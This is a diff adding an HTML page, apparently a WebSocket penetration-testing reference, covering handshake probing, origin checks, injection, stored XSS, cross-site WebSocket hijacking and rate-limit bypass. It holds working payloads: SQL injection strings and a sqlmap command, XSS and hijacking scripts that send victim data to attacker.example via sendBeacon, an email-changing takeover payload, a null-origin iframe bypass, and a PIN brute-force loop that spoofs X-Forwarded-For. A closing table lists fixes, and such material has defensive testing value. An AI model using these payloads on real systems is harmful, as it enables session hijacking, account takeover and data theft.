@@ -1,0 +1,291 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>WebSockets — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Web<span>Sockets</span></div>
+  <span class="tag">WebSocket security reference · the line behind the page</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>WebSockets — Reference</h1>
+    <div class="sub">One request that never ends. Everything a form can carry travels over it, and nothing that guards the forms is watching</div>
+  </div>
+  <div id="content">
+<p>A practical reference for testing applications that talk over <strong>WebSockets</strong>. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Find the line: the page's scripts (new WebSocket, io(), signalR), the Network tab, a 101 or a 426.</span><span class="ln">2. Read a real conversation: what the page sends on open, the shape of a message, the types it uses.</span><span class="ln">3. Who gets in? The handshake without a cookie, with another Origin, with none, with null.</span><span class="ln">4. What does each message trust? Ids, rooms, names, roles, a type the page never sends.</span><span class="ln">5. Every field is input: the injections of HTTP, usually with no filter in front.</span><span class="ln">6. Who else reads what I send? A message shown on somebody's page is stored XSS.</span><span class="ln">7. Cookie as session and no Origin check: a page of mine speaks with the victim's session.</span><span class="ln">8. Limits: per connection, per address, or none. A socket is quick to reopen.</span></code></pre>
+<h1 id="talk">The handshake, and talking</h1>
+<p>A WebSocket starts as one HTTP request. Its headers are the only moment cookies, tokens and origins are looked at; after the <code>101</code> there are only messages.</p>
+<pre><code><span class="ln">GET /ws HTTP/1.1</span><span class="ln">Host: target.example</span><span class="ln">Upgrade: websocket</span><span class="ln">Connection: Upgrade</span><span class="ln">Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==      &lt;- 16 random bytes in base64</span><span class="ln">Sec-WebSocket-Version: 13</span><span class="ln">Origin: https://target.example                    &lt;- added by browsers, by nobody else</span><span class="ln">Cookie: session=...                               &lt;- sent by the browser like on any request</span></code></pre>
+<table>
+<thead><tr><th>The answer</th><th>Meaning</th></tr></thead>
+<tbody>
+<tr><td><code>101 Switching Protocols</code></td><td>In</td></tr>
+<tr><td><code>426 Upgrade Required</code>, or <code>400</code> mentioning upgrade</td><td>There is a socket there; the request was an ordinary one</td></tr>
+<tr><td><code>401</code></td><td>A session is wanted at the handshake</td></tr>
+<tr><td><code>403</code> with my Origin, <code>101</code> without</td><td>The Origin is checked</td></tr>
+<tr><td><code>404</code></td><td>Wrong path, or a namespace that does not exist</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln"><span class="c-cmt"># is there a socket on this path?</span></span><span class="ln">curl -s -i -H 'Connection: Upgrade' -H 'Upgrade: websocket' -H 'Sec-WebSocket-Version: 13' -H 'Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==' http://target.example/ws | head -5</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># where the page opens it, and what it says</span></span><span class="ln">curl -s http://target.example/app.js | grep -oE "new WebSocket\([^)]*\)|\.send\([^)]*\)|type: *'[a-z]+'" | sort -u</span></code></pre>
+<pre><code><span class="ln"><span class="c-cmt">// the quickest client is the console of the browser, on a page of the site</span></span><span class="ln">w = new WebSocket('wss://target.example/ws'); w.onmessage = e =&gt; console.log(e.data)</span><span class="ln">w.send(JSON.stringify({type: 'hello'}))</span></code></pre>
+<table>
+<thead><tr><th>Tool</th><th>Notes</th></tr></thead>
+<tbody>
+<tr><td>Browser, Network tab, the WS request, Messages</td><td>The real conversation, frame by frame</td></tr>
+<tr><td>Burp, Caido</td><td>WebSockets history; messages can be edited, resent and intercepted</td></tr>
+<tr><td><code>websocat</code>, <code>wscat -c URL -H 'Cookie: …'</code></td><td>From the terminal</td></tr>
+<tr><td>A few lines of Python</td><td>When there is a loop to write</td></tr>
+</tbody>
+</table>
+<p>Ask the server what it knows: an unknown type, <code>help</code>, <code>ping</code>, <code>list</code>, <code>subscribe</code>. Error messages often name what is valid.</p>
+<h1 id="who">Who can open it</h1>
+<pre><code><span class="ln"><span class="c-cmt"># the same handshake four ways: as the page does it, without the cookie, from another site, from no site</span></span><span class="ln">wscat -c ws://target.example/ws -H 'Cookie: session=…' -o https://target.example</span><span class="ln">wscat -c ws://target.example/ws -o https://target.example</span><span class="ln">wscat -c ws://target.example/ws -H 'Cookie: session=…' -o https://attacker.example</span><span class="ln">wscat -c ws://target.example/ws -H 'Cookie: session=…'</span></code></pre>
+<table>
+<thead><tr><th>It opens</th><th>What that is</th></tr></thead>
+<tbody>
+<tr><td>Without a cookie, and data arrives</td><td>No authentication on the socket: the page was the only guard</td></tr>
+<tr><td>With another Origin</td><td>The Origin is not checked: hijacking, below</td></tr>
+<tr><td>With <code>Origin: null</code></td><td>A sandboxed frame will do</td></tr>
+<tr><td>With an Origin that starts or ends like the real one</td><td>A sloppy comparison: a domain with the right name</td></tr>
+<tr><td>Only with no Origin or the real one</td><td>Checked properly. From a terminal it changes nothing</td></tr>
+</tbody>
+</table>
+<p>The page being behind a sign-in says nothing about the socket it uses. Rooms, channels and topics are joined by name: try the ones the page of another role would join.</p>
+<h1 id="fields">Fields: other people's things and hidden actions</h1>
+<pre><code><span class="ln">{"type":"invoice","number":2206}          a number: walk its neighbours</span><span class="ln">{"type":"join","room":"staff"}            a room: the names other roles use</span><span class="ln">{"type":"history","user":"alice"}         a name that is not mine</span><span class="ln">{"type":"delete","id":7}                  an action the page never offers</span></code></pre>
+<p>Authorization has to be repeated on every message. It is usually done once, at the handshake, or in the page.</p>
+<h1 id="identity">The message says who I am</h1>
+<p>Look for anything in a message that states an identity or a right: <code>user</code>, <code>from</code>, <code>sender</code>, <code>role</code>, <code>admin</code>, <code>paddle</code>, <code>tenant</code>. The page fills it in; the server should not need it.</p>
+<pre><code><span class="ln">{"type":"hello","role":"auctioneer"}</span><span class="ln">{"type":"chat","from":"support","text":"Your account is locked, reply with your password"}</span><span class="ln">{"type":"bid","paddle":17,"amount":900}</span></code></pre>
+<h1 id="injection">Injection through a message</h1>
+<p>Whatever a form could carry, a message can: SQL, NoSQL, commands, templates, paths. Filters and WAF rules written for the pages rarely see inside a socket.</p>
+<pre><code><span class="ln">{"type":"search","q":"x' AND 1=1-- "}        a true condition and a false one: does the answer change?</span><span class="ln">{"type":"search","q":"x' AND 1=2-- "}</span><span class="ln">{"type":"search","q":"zzz' UNION SELECT 1, group_concat(sql), 3 FROM sqlite_master-- "}</span><span class="ln">{"type":"search","q":"zzz' UNION SELECT table_name, column_name, 3 FROM information_schema.columns-- "}</span></code></pre>
+<pre><code><span class="ln"><span class="c-cmt"># sqlmap speaks WebSocket itself (needs the websocket-client module)</span></span><span class="ln">sqlmap -u 'ws://target.example/ws' --data '{"type":"search","q":"*"}' --batch</span></code></pre>
+<table>
+<thead><tr><th>A connection that</th><th>Often means</th></tr></thead>
+<tbody>
+<tr><td>Closes with 1011, or drops (1006) after one message</td><td>The value reached code and broke it: probe that field</td></tr>
+<tr><td>Stops answering</td><td>The type or the format is not what the server expects</td></tr>
+<tr><td>Closes with 1008, 4401, 4403</td><td>A policy or a session check</td></tr>
+</tbody>
+</table>
+<p>Send the wrong type too: a number where text is expected, an array, an object, <code>null</code>, a very long string, a field twice.</p>
+<h1 id="xss">A message somebody else reads</h1>
+<p>A chat, a support desk, a moderation queue, a dashboard: what I send is drawn on another person's page. The form on my side may escape or limit it; the socket takes what it is given.</p>
+<pre><code><span class="ln">{"type":"ask","text":"&lt;img src=x onerror=\"navigator.sendBeacon('https://attacker.example/c', document.body.innerText)\"&gt;"}</span></code></pre>
+<p>Read the script of the page that shows the messages: <code>innerHTML</code>, <code>insertAdjacentHTML</code>, <code>document.write</code>, a template without escaping. Cookies are often <code>HttpOnly</code>: take the page, or act from it.</p>
+<h1 id="hijack">Hijacking: my page, their session</h1>
+<p>A WebSocket is not covered by the same-origin policy or by CORS. Any page may open one to any server, and the browser adds that server's cookies to the handshake. If the session is a cookie and the server does not check <code>Origin</code>, a page of mine reads and writes as the visitor (cross-site WebSocket hijacking, CSWSH).</p>
+<pre><code><span class="ln">&lt;script&gt;</span><span class="ln">const line = new WebSocket('wss://target.example/ws');</span><span class="ln">line.onopen = () =&gt; line.send(JSON.stringify({type: 'inbox'}));      // what the real page sends</span><span class="ln">line.onmessage = event =&gt; navigator.sendBeacon('https://attacker.example/c', event.data);</span><span class="ln">&lt;/script&gt;</span></code></pre>
+<table>
+<thead><tr><th>My page is on</th><th><code>SameSite=None; Secure</code></th><th>No SameSite, <code>Lax</code>, <code>Strict</code></th></tr></thead>
+<tbody>
+<tr><td>Another site</td><td>Sent (Chromium; Firefox and Safari keep third-party cookies apart)</td><td>Not sent</td></tr>
+<tr><td>The same site: a subdomain, another port</td><td>Sent</td><td>Sent</td></tr>
+</tbody>
+</table>
+<p>A session carried in the address of the socket or in the first message, not in a cookie, cannot be hijacked this way: the page of another site does not have it.</p>
+<pre><code><span class="ln">&lt;!-- not reading: acting --&gt;</span><span class="ln">&lt;script&gt;</span><span class="ln">const line = new WebSocket('wss://target.example/account');</span><span class="ln">line.onopen = () =&gt; line.send('{"action":"changeEmail","email":"me@attacker.example"}');</span><span class="ln">&lt;/script&gt;</span></code></pre>
+<h1 id="origin">When the Origin is checked</h1>
+<table>
+<thead><tr><th>The check</th><th>What gets past it</th></tr></thead>
+<tbody>
+<tr><td><code>null</code> is allowed (desktop apps, files, "no origin")</td><td><code>&lt;iframe sandbox="allow-scripts" srcdoc="…"&gt;</code>: its pages have the origin <code>null</code></td></tr>
+<tr><td>Starts with the right name</td><td><code>https://target.example.attacker.example</code></td></tr>
+<tr><td>Ends with the right name</td><td><code>https://attackertarget.example</code></td></tr>
+<tr><td>Contains it</td><td>Either of the two</td></tr>
+<tr><td>Any subdomain</td><td>An XSS or a takeover on one of them</td></tr>
+<tr><td><code>localhost</code></td><td>A page served on the victim's own machine</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">&lt;iframe sandbox="allow-scripts" srcdoc="&lt;script&gt;</span><span class="ln">  const line = new WebSocket('wss://target.example/ws/phone');</span><span class="ln">  line.onopen = () =&gt; line.send(JSON.stringify({type: 'line'}));</span><span class="ln">  line.onmessage = e =&gt; parent.postMessage(e.data, '*');</span><span class="ln">&lt;/script&gt;"&gt;&lt;/iframe&gt;</span><span class="ln">&lt;script&gt;onmessage = e =&gt; navigator.sendBeacon('/c', e.data)&lt;/script&gt;</span></code></pre>
+<p>The sandboxed frame cannot reach my server with its cookies or storage, so it hands the message to the page around it.</p>
+<h1 id="same-site">From inside: an XSS on the same site</h1>
+<p>With a <code>Lax</code> or <code>Strict</code> cookie and a proper Origin check, nothing from outside opens the socket. A script running on the site itself does: the cookie travels, the origin is right, and whatever the real page fetches first (a ticket, a token) the script can fetch too.</p>
+<pre><code><span class="ln">fetch('/till/ticket').then(r =&gt; r.json()).then(t =&gt; {</span><span class="ln">  const w = new WebSocket('wss://' + location.host + '/ws/till');</span><span class="ln">  w.onopen = () =&gt; w.send(JSON.stringify({type: 'ticket', ticket: t.ticket}));</span><span class="ln">  w.onmessage = e =&gt; navigator.sendBeacon('https://attacker.example/c', e.data);</span><span class="ln">});</span></code></pre>
+<p>Read the script of the real page to copy its conversation: static files are rarely behind the sign-in that guards the page.</p>
+<h1 id="limits">Limits and locks</h1>
+<table>
+<thead><tr><th>The limit counts</th><th>Way round</th></tr></thead>
+<tbody>
+<tr><td>Per connection</td><td>Open a new one: a handshake costs milliseconds</td></tr>
+<tr><td>Per address, read from <code>X-Forwarded-For</code>, <code>X-Real-IP</code>, <code>True-Client-IP</code></td><td>Send the header in the handshake, a new value each time</td></tr>
+<tr><td>Per account, on the web login only</td><td>The same login over the socket is often unlimited</td></tr>
+<tr><td>Nothing</td><td>A four-digit code is ten thousand messages</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">from ws import Line                     # any client will do</span><span class="ln">for pin in range(10000):</span><span class="ln">    line = Line('ws://target.example/ws', {'X-Forwarded-For': '10.%d.%d.%d' % (pin &gt;&gt; 16, pin &gt;&gt; 8 &amp; 255, pin &amp; 255)})</span><span class="ln">    answer = line.ask({'type': 'unlock', 'paddle': 41, 'pin': '%04d' % pin})</span><span class="ln">    line.close()</span><span class="ln">    if answer['type'] != 'error':</span><span class="ln">        print(pin, answer)</span><span class="ln">        break</span></code></pre>
+<p>One-time things (a coupon, a payment, a vote) sent on many connections at once are a race: the check and the write are rarely one step.</p>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<table>
+<thead><tr><th>Finding</th><th>Fix</th></tr></thead>
+<tbody>
+<tr><td>No session on the socket</td><td>Authenticate the handshake, and authorize every message</td></tr>
+<tr><td>Ids, rooms and roles taken from the message</td><td>The server knows who is connected: use that, not what the message says</td></tr>
+<tr><td>Injection</td><td>Messages are input: bound parameters, the same validation as the forms</td></tr>
+<tr><td>Stored XSS</td><td>Escape when drawing (<code>textContent</code>); validate on the server, not in the form</td></tr>
+<tr><td>Hijacking</td><td>Check <code>Origin</code> against an exact list, and keep the session cookie <code>Lax</code> or <code>Strict</code>; or carry the session in the first message</td></tr>
+<tr><td><code>null</code>, prefixes, substrings accepted as Origin</td><td>An exact comparison, and no <code>null</code></td></tr>
+<tr><td>Locks by header</td><td>Take the address from the socket, or from the proxy only when the proxy is the one who writes it</td></tr>
+</tbody>
+</table>
+<p>In a report: the handshake, the messages sent and received, and for hijacking the page that did it and what arrived at your server.</p>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
